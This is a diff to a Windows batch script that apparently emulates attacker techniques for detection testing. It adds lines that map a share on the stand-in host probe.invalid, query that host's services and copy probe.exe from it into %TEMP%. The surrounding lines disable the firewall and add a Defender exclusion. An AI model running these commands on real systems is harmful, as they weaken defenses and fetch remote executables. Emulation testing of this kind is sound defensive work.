@@ -43,6 +43,11 @@ net.exe user >nul 2>&1
 nltest.exe /domain_trusts >nul 2>&1
 netstat.exe -ano >nul 2>&1
 
+rem Lateral movement: a remote share, a remote service and a remote copy.
+net.exe use Z: \\probe.invalid\share >nul 2>&1
+sc.exe \\probe.invalid query >nul 2>&1
+cmd.exe /c copy \\probe.invalid\share\probe.exe "%TEMP%\probe-copy.exe" >nul 2>&1
+
 rem Defense evasion: an exclusion, the firewall, audit policy and an event log.
 reg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" /v "%TEMP%" /d 0 /f >nul 2>&1
 netsh.exe advfirewall set allprofiles state off >nul 2>&1
